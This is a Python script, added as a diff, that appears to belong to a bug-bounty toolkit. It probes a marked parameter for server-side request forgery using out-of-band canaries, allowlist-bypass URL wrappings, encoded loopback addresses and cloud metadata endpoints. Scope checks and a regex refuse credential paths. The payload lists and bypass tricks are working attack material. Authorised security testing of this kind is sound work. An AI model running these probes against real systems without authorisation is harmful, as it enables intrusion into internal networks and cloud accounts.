@@ -1,0 +1,193 @@
+#!/usr/bin/env python3
+r"""
+ssrf-probe — prove server-side request forgery safely, one injection point at a time. Through Caido, scope-checked on
+the TARGET, BB header, paced (bin/hbnet.py). Mark the injection point with FUZZ.
+
+  ssrf-probe 'https://h/preview?url=FUZZ'                          GET param
+  ssrf-probe 'https://h/api/import' --data 'url=FUZZ'              POST form      (--json '{"src":"FUZZ"}' for JSON)
+  ssrf-probe '…' --header 'X-Forwarded-Host: FUZZ'                 header sinks
+  options: --account NAME · --method M · --label name (default from host+param) · --wait 8 (seconds for callbacks)
+           --allowed HOST   the sink only accepts URLs "on" HOST (allowlist): every payload is also tried wrapped in
+                            allowlist bypasses (HOST@target, target?HOST, target#HOST, target\@HOST, HOST%23@target, …);
+                            the first wrapping that gets the canary through is reused for the internal/metadata steps
+
+Steps (each only when asked; the canary step always runs):
+  1. CANARY   the sink gets a unique URL on YOUR server → response contains your marker = FULL-READ SSRF;
+              a callback arrives (DNS/HTTP) = BLIND SSRF. Default canary = bin/oob (interactsh, needs `bin/oob start`);
+              --canary http://your.server/ --hits http://your.server/_hits  for a self-hosted canary that logs paths.
+  2. --internal [--ports 80,8080] [--path /]   loopback reach with ~16 address encodings (decimal, hex, octal, short,
+              IPv6, IPv4-mapped, DNS names that resolve to 127.0.0.1, userinfo @, redirect via --redirector URL?to=),
+              compared with a literal 127.0.0.1 (often blocked) and an unroutable control (192.0.2.1). Max 5 ports —
+              this is a reach test, not a port scan.
+  3. --metadata  cloud metadata ROOT/identity paths only (AWS/GCP/Azure/DigitalOcean/Alibaba/Oracle, + encodings of
+              169.254.169.254). A GCP/Azure "missing header" error also proves reach.
+HARD GUARD (also on --path): never requests credential/token/user-data paths (iam/security-credentials/<role>,
+identity-credentials, service-accounts/*/token, /user-data, …). Reaching the metadata root is the proof; stop there.
+Output: findings/ssrf/probe.jsonl. Verdicts: FULL-READ · BLIND (callback) · REACHED (internal) · BLOCKED · NO-ROUTE · ERROR.
+"""
+import os, re, sys, json, time, subprocess, secrets, difflib, urllib.parse, urllib.request
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+import hbnet
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+FORBIDDEN = re.compile(r"security-credentials/[^/?#\s]+|identity-credentials|service-accounts/[^/]+/(token|identity)|/token\b|"
+                       r"user-data|/keys?\b|secret|password|\.aws/credentials|/proc/self/environ", re.I)
+LOOP = ["127.0.0.1", "localhost", "2130706433", "0x7f000001", "0177.0.0.1", "017700000001", "127.1", "127.0.1", "127.000.000.001",
+        "[::1]", "[::ffff:127.0.0.1]", "[0:0:0:0:0:ffff:7f00:1]", "0.0.0.0", "0", "localtest.me", "127.0.0.1.nip.io"]
+META = [("aws", "http://169.254.169.254/latest/meta-data/"), ("aws-decimal", "http://2852039166/latest/meta-data/"),
+        ("aws-hex", "http://0xa9fea9fe/latest/meta-data/"), ("aws-ipv6", "http://[fd00:ec2::254]/latest/meta-data/"),
+        ("aws-name", "http://instance-data/latest/meta-data/"), ("gcp", "http://metadata.google.internal/computeMetadata/v1/"),
+        ("gcp-ip", "http://169.254.169.254/computeMetadata/v1/"), ("azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01"),
+        ("digitalocean", "http://169.254.169.254/metadata/v1/"), ("alibaba", "http://100.100.100.200/latest/meta-data/"),
+        ("oracle", "http://169.254.169.254/opc/v2/instance/")]
+META_SIG = re.compile(r"ami-id|instance-id|local-ipv4|security-credentials|computeMetadata|Metadata-Flavor|Required metadata header|"
+                      r"droplet_id|\"compute\"\s*:|\"availabilityDomain\"|zone-id|serial-number|hostname\n", re.I)
+
+def enc(v, where):
+    if where == "json": return json.dumps(v)[1:-1]
+    if where == "raw": return v
+    return urllib.parse.quote(v, safe="")
+
+def build(a):
+    opt = lambda k, d=None: a[a.index(k) + 1] if k in a else d
+    url = next((x for x in a if x.startswith("http") and x not in (opt("--canary"), opt("--hits"), opt("--redirector"))), None)
+    if not url: sys.exit("ssrf-probe: give the target URL (with FUZZ, or use --data/--json/--header with FUZZ)")
+    data, js, hdr = opt("--data"), opt("--json"), opt("--header")
+    if not any("FUZZ" in (x or "") for x in (url, data, js, hdr)): sys.exit("ssrf-probe: mark the injection point with FUZZ")
+    method = (opt("--method") or ("POST" if data or js else "GET")).upper()
+    def send(v):
+        u = url.replace("FUZZ", enc(v, "q"))
+        h, body = {}, None
+        if data is not None: body = data.replace("FUZZ", enc(v, "q")); h["Content-Type"] = "application/x-www-form-urlencoded"
+        if js is not None: body = js.replace("FUZZ", enc(v, "json")); h["Content-Type"] = "application/json"
+        if hdr: k, _, hv = hdr.partition(":"); h[k.strip()] = hv.strip().replace("FUZZ", v)
+        t = time.time(); r = hbnet.request(method, u, body, headers=h, timeout=20, max_bytes=300000)
+        return r, time.time() - t
+    return url, method, send
+
+def text(r): return (r[2] or b"").decode("utf-8", "replace") if r else ""
+def short(r):
+    if not r: return "-"
+    t = re.search(r"<title>(.*?)</title>|\"title\"\s*:\s*\"([^\"]{1,60})", text(r), re.I | re.S)
+    snip = (t.group(1) or t.group(2)) if t else re.sub(r"\s+", " ", text(r))[:70]
+    return f"{r[0]} {len(r[2] or b''):>6}B  {snip.strip()[:70]}"
+
+def hits_for(token, label, hits_url):
+    if hits_url:
+        try:
+            h = urllib.parse.urlsplit(hits_url).hostname
+            r = hbnet.get(hits_url) if hbnet.host_ok(h) else (200, {}, urllib.request.build_opener(urllib.request.ProxyHandler({})).open(hits_url, timeout=10).read())
+            return [l for l in re.split(r"[\n{]", text(r)) if token in l]
+        except Exception as e: return [f"(could not read hits: {e})"]
+    out = subprocess.run([os.path.join(ROOT, "bin", "oob"), "hits", label], capture_output=True, text=True).stdout
+    return [l for l in out.splitlines() if token in l or label in l]
+
+def main(a):
+    if not a or a[0] in ("-h", "--help"): print(__doc__); return
+    hbnet.need_proxy()
+    opt = lambda k, d=None: a[a.index(k) + 1] if k in a else d
+    if opt("--account"): hbnet.set_account(opt("--account"))
+    url, method, send = build(a)
+    th = urllib.parse.urlsplit(url).hostname
+    if not hbnet.host_ok(th): sys.exit(f"ssrf-probe: DENY {th} is not in scope")
+    for x in (opt("--path") or "", opt("--redirector") or ""):
+        if FORBIDDEN.search(x): sys.exit(f"ssrf-probe: refusing {x!r} — credential/token paths are never requested (stop at the root)")
+    param = "fuzz"
+    for src, rx in ((urllib.parse.urlsplit(url).query, r"(?:^|&)([^=&]+)=FUZZ"), (opt("--data") or "", r"(?:^|&)([^=&]+)=FUZZ"),
+                    (opt("--json") or "", r"\"([^\"]+)\"\s*:\s*\"FUZZ"), (opt("--header") or "", r"^([^:]+):.*FUZZ")):
+        m = re.search(rx, src)
+        if m: param = m.group(1).strip(); break
+    label = re.sub(r"[^a-z0-9-]", "-", (opt("--label") or f"ssrf-{th.split('.')[0]}-{param}").lower())[:40]
+    wait = int(opt("--wait", "8")); rows = []
+    print(f"{method} {url}   param={param}")
+
+    # 1. canary
+    token = secrets.token_hex(4)
+    if opt("--canary"):
+        curl = opt("--canary").rstrip("/") + f"/{label}-{token}"
+    else:
+        r = subprocess.run([os.path.join(ROOT, "bin", "oob"), "url", label], capture_output=True, text=True)
+        host = r.stdout.strip().split()[-1] if r.returncode == 0 and r.stdout.strip() else ""
+        if not host: sys.exit("ssrf-probe: no canary — run `bin/oob start` or pass --canary/--hits")
+        token = host.split(".")[0]; curl = f"http://{host}/{token}"
+    allowed = opt("--allowed")
+    def wraps(target):
+        yield "plain", target
+        if not allowed: return
+        u = urllib.parse.urlsplit(target); hp = u.netloc; rest = (u.path or "/") + ("?" + u.query if u.query else "")
+        yield "userinfo", f"{u.scheme}://{allowed}@{hp}{rest}"
+        yield "query", target + ("&" if u.query else "?") + allowed
+        yield "fragment", target + "#" + allowed
+        yield "backslash-at", f"{u.scheme}://{hp}\\@{allowed}{rest}"
+        yield "enc-hash-at", f"{u.scheme}://{allowed}%23@{hp}{rest}"
+        yield "path", f"{u.scheme}://{hp}/{allowed}{rest}"
+        yield "subdomain-suffix", f"{u.scheme}://{allowed}.{hp}{rest}"
+    wrap = None; cb = []; v = "NONE"
+    for wname, pl in wraps(curl):
+        tk = token
+        r, dt = send(pl)
+        body = text(r)
+        full = bool(r and (tk in body or tk[::-1] in body or "canary-ok" in body))
+        time.sleep(wait if not full else 1)
+        cb = hits_for(tk, label, opt("--hits"))
+        v = "FULL-READ" if full else "BLIND" if cb else "NONE"
+        print(f"  CANARY   {v:<10} {short(r)}" + (f"   callbacks: {len(cb)}" if cb else "") + f"\n           sent {pl}" + (f"   [{wname}]" if allowed else ""))
+        for l in cb[:3]: print(f"           ↳ {l.strip()[:150]}")
+        rows.append({"step": "canary", "wrap": wname, "payload": pl, "verdict": v, "status": r[0] if r else None, "len": len(r[2] or b"") if r else 0, "callbacks": cb[:5], "secs": round(dt, 2)})
+        if v != "NONE": wrap = wname; break
+    if allowed and not wrap: print("  (no allowlist wrapping got the canary through; internal/metadata steps use all wrappings on the literal address only)")
+    def wrapped(target):
+        if not allowed: return [("plain", target)]
+        ws = list(wraps(target))
+        return [w for w in ws if w[0] == wrap] if wrap else ws
+
+    # 2. internal reach
+    if "--internal" in a:
+        ports = [p for p in (opt("--ports") or "80").split(",") if p.strip().isdigit()][:5]
+        path = opt("--path", "/")
+        if not path.startswith("/"): path = "/" + path
+        for port in ports:
+            pp = "" if port == "80" else f":{port}"
+            W = lambda t: wrapped(t)[0][1]
+            ctl, _ = send(W(f"http://192.0.2.1{pp}{path}")); lit, _ = send(W(f"http://127.0.0.1{pp}{path}"))
+            print(f"  port {port}:  control(192.0.2.1) {short(ctl)}\n           literal(127.0.0.1) {short(lit)}")
+            variants = [(x, f"http://{x}{pp}{path}") for x in LOOP[1:]]
+            ch = urllib.parse.urlsplit(curl).hostname
+            variants.append(("userinfo-@", f"http://{ch}@127.0.0.1{pp}{path}"))
+            if opt("--redirector"): variants.append(("redirect", opt("--redirector") + urllib.parse.quote(f"http://127.0.0.1{pp}{path}", safe="")))
+            if allowed and not wrap: variants = [(f"127.0.0.1/{w}", x) for w, x in wrapped(f"http://127.1{pp}{path}")]
+            else: variants = [(n, W(x)) for n, x in variants]
+            for name, pl in variants:
+                rr, _ = send(pl)
+                same_ctl = rr and ctl and rr[0] == ctl[0] and difflib.SequenceMatcher(None, text(rr)[:4000], text(ctl)[:4000]).ratio() > 0.9
+                same_lit = rr and lit and rr[0] == lit[0] and difflib.SequenceMatcher(None, text(rr)[:4000], text(lit)[:4000]).ratio() > 0.9
+                lit_ok = lit and 200 <= lit[0] < 300 and not same_ctl
+                if not rr: vv = "ERROR"
+                elif same_ctl: vv = "NO-ROUTE"
+                elif same_lit and not lit_ok: vv = "BLOCKED"
+                elif 200 <= rr[0] < 300 and not same_ctl: vv = "REACHED"
+                else: vv = f"HTTP-{rr[0]}"
+                if vv not in ("BLOCKED", "NO-ROUTE") or "--all" in a: print(f"    {vv:<9} {name:<26} {short(rr)}")
+                rows.append({"step": "internal", "port": port, "variant": name, "payload": pl, "verdict": vv, "status": rr[0] if rr else None})
+            if lit and 200 <= lit[0] < 300 and not (ctl and lit[0] == ctl[0] and text(lit)[:2000] == text(ctl)[:2000]):
+                print(f"    REACHED   literal 127.0.0.1 — no filter at all")
+                rows.append({"step": "internal", "port": port, "variant": "literal", "payload": f"http://127.0.0.1{pp}{path}", "verdict": "REACHED", "status": lit[0]})
+
+    # 3. cloud metadata (roots only)
+    if "--metadata" in a:
+        for name, pl in META:
+            assert not FORBIDDEN.search(pl)
+            pl = wrapped(pl)[0][1]
+            rr, _ = send(pl)
+            vv = "REACHED" if rr and META_SIG.search(text(rr)) else "no"
+            if vv == "REACHED" or "--all" in a: print(f"  META     {vv:<9} {name:<14} {short(rr)}")
+            rows.append({"step": "metadata", "variant": name, "payload": pl, "verdict": vv, "status": rr[0] if rr else None})
+        if not any(x["step"] == "metadata" and x["verdict"] == "REACHED" for x in rows): print("  META     no metadata signature in any response")
+
+    outp = opt("--out", os.path.join(ROOT, "findings", "ssrf", "probe.jsonl"))
+    os.makedirs(os.path.dirname(outp), exist_ok=True)
+    with open(outp, "a") as f: f.write(json.dumps({"t": time.strftime("%F %T"), "method": method, "url": url, "param": param, "label": label, "results": rows}) + "\n")
+    good = [x for x in rows if x["verdict"] in ("FULL-READ", "BLIND", "REACHED")]
+    print(f"[ssrf-probe] {len(good)} positive result(s) -> {outp}" + ("   NEXT: prove impact minimally (chapter 08) — stop at metadata root / internal page title" if good else ""), file=sys.stderr)
+
+if __name__ == "__main__": main(sys.argv[1:])
